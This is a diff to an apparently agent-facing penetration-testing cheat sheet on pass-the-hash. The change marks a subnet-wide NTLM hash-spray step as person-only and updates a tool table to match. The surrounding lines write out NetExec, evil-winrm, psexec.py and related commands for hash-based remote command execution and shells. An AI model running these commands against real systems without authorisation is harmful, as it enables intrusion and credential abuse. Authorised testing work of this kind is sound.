@@ -54,6 +54,7 @@ nxc smb <TARGET> -u '<USER>' -H '<NTLM_HASH>' -x 'whoami'
 # Execute PowerShell command
 nxc smb <TARGET> -u '<USER>' -H '<NTLM_HASH>' -X 'Get-Process'
 
+# PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 # Check local admin on multiple hosts (spray hash)
 nxc smb <SUBNET>/24 -u '<USER>' -H '<NTLM_HASH>' | tee pth_spray_<TARGET>.log
 
@@ -389,7 +390,7 @@ proxychains evil-winrm -i <INTERNAL_TARGET> -u '<USER>' -H '<NTLM_HASH>'
 
 | Tool | Purpose | Key Flags |
 |------|---------|-----------|
-| NetExec (nxc) | PtH, spray, enum, file ops | `-H`, `-x`, `-X`, `--shares` |
+| NetExec (nxc) | PtH, spray (person only), enum, file ops | `-H`, `-x`, `-X`, `--shares` |
 | psexec.py | SYSTEM shell via service | `-hashes`, `-service-name` |
 | wmiexec.py | Semi-interactive user shell | `-hashes`, `-share` |
 | smbexec.py | Shell via SMB service | `-hashes` |
